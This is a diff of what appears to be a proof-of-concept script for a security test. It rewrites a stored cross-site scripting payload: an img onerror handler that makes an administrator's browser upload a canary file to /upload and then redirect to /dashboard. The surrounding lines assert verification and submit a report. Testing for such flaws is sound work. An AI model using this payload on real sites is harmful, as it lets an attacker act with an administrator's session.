@@ -41,14 +41,7 @@ assert verified["verified"] is True
 
 proof_name = "admin-browser-" + uuid.uuid4().hex[:10] + ".jpg"
 details = (
-    '<img src=x onerror="(async()=>{'
-    'const data=new FormData();'
-    'data.append(\\'file\\',new Blob([\\'ADMIN_BROWSER_CANARY\\'],{type:\\'image/jpeg\\'}),\\''
-    + proof_name +
-    '\\');'
-    'await fetch(\\'/upload\\',{method:\\'POST\\',body:data});'
-    'location.href=\\'/dashboard\\';'
-    '})()">'
+    f"""<img src=x onerror="(async()=>{{const data=new FormData();data.append('file',new Blob(['ADMIN_BROWSER_CANARY'],{{type:'image/jpeg'}}),'{proof_name}');await fetch('/upload',{{method:'POST',body:data}});location.href='/dashboard';}})()">"""
 )
 
 report = gql(
